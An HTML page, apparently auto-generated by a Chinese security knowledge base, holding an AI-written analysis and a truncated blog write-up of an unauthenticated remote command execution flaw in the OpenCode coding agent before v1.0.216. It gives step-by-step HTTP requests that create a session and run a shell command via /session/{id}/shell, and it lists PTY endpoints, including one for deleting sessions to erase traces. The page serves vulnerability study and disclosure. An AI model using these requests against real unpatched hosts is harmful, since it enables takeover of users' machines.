@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OpenCode 未认证远程命令执行漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>OpenCode 未认证远程命令执行漏洞分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-14
+ · 作者：真爱和自由 · <a href="https://xz.aliyun.com/news/91191" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+OpenCode 是一个开源的 AI 编码代理（AI Coding Agent），在 GitHub 上拥有超过 66k star，近期热度极高。该漏洞存在于 v1.0.216 之前的版本：OpenCode 会自动启动一个未经认证的 HTTP 服务器（默认监听 127.0.0.1:4096），允许任何本地进程或任何可跨域访问（CORS）的恶意网站，以运行用户的权限执行任意 shell 命令。该漏洞已在 v1.0.216 版本中修复。
+
+【时间线】
+- 受影响版本：v1.0.215 及之前版本（文章基于 v1.0.215 复现分析）
+- 修复版本：v1.0.216
+- 文章发布日期：2026-01-14
+
+【攻击原理】
+1. 未认证服务器：OpenCode 启动时自动运行 HTTP 服务器，整个应用没有任何认证中间件，所有端点（/global/health、/session、/session/:id/shell、/pty、/file/content 等）均可未授权访问。
+2. 宽松 CORS 配置：server.ts 第 107 行使用 .use(cors()) 配置了宽松的 CORS 策略，允许任意源跨域访问。这意味着用户在浏览器中访问恶意网页时，网页中的 JavaScript 可直接向本地 localhost:4096 发起跨域请求，实现无交互的 drive-by 远程命令执行。
+3. Agent 工具能力暴露：shell 命令执行、PTY 交互终端、文件内容读取本是 AI 编码代理的核心工具能力，因控制平面缺乏认证与访问控制，这些高危能力可被任意调用者劫持。
+
+【攻击详情】
+1. Session 命令执行链路：攻击者先通过 POST /session 创建会话（无需有效参数，仅需空 JSON {}），记录返回的 session ID；随后调用 POST /session/{id}/shell，请求体传入 {&#34;agent&#34;: &#34;build&#34;, &#34;command&#34;: &#34;id&#34;} 即可以用户权限执行任意命令。代码层面：server.ts:1431 的路由处理器无任何认证检查，直接调用 SessionPrompt.shell()；prompt.ts:1181 中 spawn(shell, args, {...}) 直接将用户输入的 command 参数传入子进程执行。
+2. PTY 攻击面（利用方式更多）：POST /pty 可创建 PTY 会话（支持指定 command、args、cwd、title）；GET /pty 列出所有 PTY；WebSocket /pty/{id}/connect 提供双向通信，可发送命令并接收输出，实现完整交互式 shell；DELETE /pty/{id} 删除会话消除痕迹。文章提供了完整的 Python 利用脚本（基于 aiohttp + websockets），支持 list/create/exec/delete/shell 五种操作模式，可一键创建 PTY 并执行命令或进入交互式 shell。
+3. 跨域攻击场景：由于 CORS 完全开放且无认证，恶意网站可在受害者不知情的情况下劫持其本地运行的 OpenCode 实例执行命令，攻击入口隐蔽（本地回环地址监听，用户难以察觉）。
+
+【攻击特征】
+- 完全未授权：无认证中间件，所有端点可直接访问；
+- CORS 全开放：攻击面从本地进程扩展至任意恶意网页（浏览器 drive-by 攻击）；
+- 权限继承：RCE 权限等同于运行 OpenCode 的用户权限；
+- 多攻击路径：session shell 端点与 PTY/WebSocket 端点均可独立实现命令执行，还伴随任意文件读取（/file/content）；
+- 无需 AI 交互：攻击者无需与 AI 模型对话、无需提示词注入，直接调用 Agent 底层工具 API 即可获得主机控制权。
+
+【AI Agent 安全视角】
+该漏洞是 AI Agent 安全领域的典型案例：OpenCode 作为具备 shell 执行、PTY 终端、文件读写等高危工具能力的 AI 编码代理，其自动启动的控制接口（HTTP 服务器）缺乏认证、鉴权与来源校验，导致 Agent 的强大工具能力可被任意本地进程或恶意网站劫持。这揭示了 AI Agent 普遍存在的安全风险——Agent 被赋予的权限越大（执行命令、访问文件系统），其控制平面的安全防护（认证、CORS 限制、绑定校验）就越关键，否则 Agent 反而成为主机沦陷的直接入口。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:35:24</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">OpenCode 未认证远程命令执行漏洞
+前言
+Opencode 最近也是很火，看着公众号天天都在推，结果一番，翻到了还有未授权命令执行漏洞，于是来分析分析
+在github 已经是超过 66k star 了
+漏洞描述
+OpenCode 是一个开源的人工智能编码代理。在升级到版本 1.0.216 之前，OpenCode 会自动启动未经验证的 HTTP 服务器，允许任何本地进程（或通过允许 CORS 的任何网站）以用户的权限执行任意 shell 命令。这一漏洞已在版本 1.0.216 中得到修复。
+环境搭建
+# 1. 克隆源码
+git clone https://github.com/sst/opencode.git
+cd opencode
+git checkout v1.0.215
+
+# 2. 安装依赖
+bun install
+
+# 3. 启动服务器
+bun run dev
+服务器默认监听
+http://127.0.0.1:4096
+，无需任何认证即可访问
+验证是否搭建成功
+GET /global/health HTTP/1.1
+Host: 127.0.0.1:4096
+Sec-Fetch-Dest: document
+sec-ch-ua: &#34;Not(A:Brand&#34;;v=&#34;99&#34;, &#34;Google Chrome&#34;;v=&#34;133&#34;, &#34;Chromium&#34;;v=&#34;133&#34;
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: &#34;macOS&#34;
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Mode: navigate
+Accept-Language: zh-CN,zh;q=0.9
+Accept-Encoding: gzip, deflate, br, zstd
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Sec-Fetch-User: ?1
+Sec-Fetch-Site: none
+漏洞复现
+复现步骤
+首先创建一个会话
+我们不需要传入参数的，但是必须得有下面的 json
+POST /session HTTP/1.1
+Host: 127.0.0.1:4096
+Sec-Fetch-Dest: document
+sec-ch-ua: &#34;Not(A:Brand&#34;;v=&#34;99&#34;, &#34;Google Chrome&#34;;v=&#34;133&#34;, &#34;Chromium&#34;;v=&#34;133&#34;
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: &#34;macOS&#34;
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Mode: navigate
+Accept-Language: zh-CN,zh;q=0.9
+Accept-Encoding: gzip, deflate, br, zstd
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Sec-Fetch-User: ?1
+Sec-Fetch-Site: none
+Content-Type: application/json
+
+{}
+记录 id
+就可以直接执行命令了，而且这个端点未授权
+POST /session/ses_44874a715ffe6vy17LRP4Uuj0N/shell HTTP/1.1
+Host: 127.0.0.1:4096
+Sec-Fetch-Dest: document
+sec-ch-ua: &#34;Not(A:Brand&#34;;v=&#34;99&#34;, &#34;Google Chrome&#34;;v=&#34;133&#34;, &#34;Chromium&#34;;v=&#34;133&#34;
+sec-ch-ua-mobile: ?0
+sec-ch-ua-platform: &#34;macOS&#34;
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Mode: navigate
+Accept-Language: zh-CN,zh;q=0.9
+Accept-Encoding: gzip, deflate, br, zstd
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36
+Sec-Fetch-User: ?1
+Sec-Fetch-Site: none
+Content-Type: application/json
+
+{&#34;agent&#34;: &#34;build&#34;, &#34;command&#34;: &#34;id&#34;}
+pty 路由的话利用方法还更多
+| 方法      | 端点              | 说明                         |
+|-----------|-------------------|------------------------------|
+| POST      | /pty              | 创建 PTY 会话                |
+| GET       | /pty              | 列出所有 PTY                 |
+| GET       | /pty/{id}         | 获取 PTY 信息                |
+| WebSocket | /pty/{id}/connect | 双向通信：发送命令、接收输出 |
+| DELETE    | /pty/{id}         | 删除 PTY                  
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
